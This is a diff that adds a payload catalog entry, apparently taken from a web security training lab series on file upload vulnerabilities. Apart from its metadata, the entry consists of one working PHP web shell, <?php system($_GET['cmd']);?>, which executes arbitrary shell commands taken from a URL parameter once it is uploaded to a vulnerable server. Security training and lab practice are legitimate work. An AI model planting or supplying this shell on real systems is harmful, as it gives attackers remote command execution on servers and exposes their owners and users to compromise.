@@ -1,0 +1,24 @@
+id: wsa/file-upload-vulnerabilities/lab-01/test.php
+title: test.php
+category: Payloads
+tool: null
+vuln_class: File Upload Vulnerabilities
+tags:
+- wsa
+- file-upload-vulnerabilities
+- php
+source_repo: Web-Security-Academy-Series
+source_path: file-upload-vulnerabilities/lab-01/test.php
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/file-upload-vulnerabilities/lab-01/test.php
+source_license: GPL-3.0-or-later
+upstream_hash: 200899eda8ca64aa52f7cca91cf9e51ca4fece4fe5db62bbf5f8ff0c01a35e27
+ingest_hash: f1277c1229278ecfbd65729bcecfce16418e8311f2da125ecc7ac4d4482ae498
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # test.php
+
+  ```php
+  <?php system($_GET['cmd']);?>
+  ```
